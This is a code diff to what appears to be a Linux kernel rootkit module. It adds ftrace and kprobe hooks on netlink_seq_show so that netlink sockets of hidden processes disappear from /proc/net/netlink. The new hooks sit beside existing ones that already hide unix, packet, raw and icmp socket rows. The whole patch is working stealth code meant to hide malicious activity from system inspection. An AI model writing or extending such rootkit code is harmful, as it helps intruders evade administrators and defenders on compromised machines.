@@ -918,6 +918,7 @@ static asmlinkage long (*orig_unix_seq_show)(struct seq_file *seq, void *v);
 static asmlinkage long (*orig_packet_seq_show)(struct seq_file *seq, void *v);
 static asmlinkage long (*orig_raw_seq_show)(struct seq_file *seq, void *v);
 static asmlinkage long (*orig_icmp_seq_show)(struct seq_file *seq, void *v);
+static asmlinkage long (*orig_netlink_seq_show)(struct seq_file *seq, void *v);
 
 /* One bound address, either namespace:
  * - pathname: sun_path[0] != '\0', match the full path and the .cache_
@@ -1078,6 +1079,20 @@ static notrace asmlinkage long hooked_icmp_seq_show(struct seq_file *seq,
         return 0;
     return orig_icmp_seq_show(seq, v);
 }
+/* KP-P4: /proc/net/netlink lists netlink sockets (portid, inode, uid).
+ * A hidden process monitoring routes/uevents would leak there. Same
+ * inode test, same contract. */
+static notrace asmlinkage long hooked_netlink_seq_show(struct seq_file *seq,
+                                                       void *v)
+{
+    struct sock *sk = v;
+
+    if (v == SEQ_START_TOKEN || !sk || (unsigned long)sk < PAGE_SIZE)
+        return orig_netlink_seq_show(seq, v);
+    if (packet_sock_hidden(sk))
+        return 0;
+    return orig_netlink_seq_show(seq, v);
+}
 
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
@@ -1097,6 +1112,9 @@ static struct ftrace_hook hooks[] = {
     HOOK("raw_seq_show", hooked_raw_seq_show, &orig_raw_seq_show),
     /* KP-P3: ping-socket rows vanish from /proc/net/icmp. */
     HOOK("icmp_seq_show", hooked_icmp_seq_show, &orig_icmp_seq_show),
+    /* KP-P4: netlink-socket rows vanish from /proc/net/netlink. */
+    HOOK("netlink_seq_show", hooked_netlink_seq_show,
+         &orig_netlink_seq_show),
 };
 #else
 /* v8.8 (N1): <4.17 kprobe NCH_KPRE backend.
@@ -1286,6 +1304,17 @@ static int hook_icmp_seq_show_kp(struct pt_regs *regs)
         return 0;
     return packet_sock_hidden(sk) ? NCH_HIDE_ZERO : 0;
 }
+/* KP-P4 kprobe backend: netlink_seq_show(seq, v) — v in dx. */
+static int hook_netlink_seq_show_kp(struct pt_regs *regs)
+{
+    void *v = (void *)regs->dx;
+    struct sock *sk = v;
+
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE)
+        return 0;
+    return packet_sock_hidden(sk) ? NCH_HIDE_ZERO : 0;
+}
 
 /* P6 phase 7: inet_bind port-guard on the kprobe backend. C-ABI entry
  * args: fd=di, umymaddr=si, addrlen=dx (x64 and int-0x80 callers reach
@@ -1465,6 +1494,7 @@ static struct ftrace_hook hooks[] = {
     HOOK("packet_seq_show", hook_packet_seq_show_kp, NULL),
     HOOK("raw_seq_show", hook_raw_seq_show_kp, NULL),
     HOOK("icmp_seq_show", hook_icmp_seq_show_kp, NULL),
+    HOOK("netlink_seq_show", hook_netlink_seq_show_kp, NULL),
     HOOK("sys_bind", hook_inet_bind_kp, NULL),
     HOOK("tpacket_rcv", hook_tpacket_rcv_kp, NULL),
     KHOOK_KRET("ctnetlink_dump_table", ctnetlink_dump_entry, ctnetlink_dump_ret,
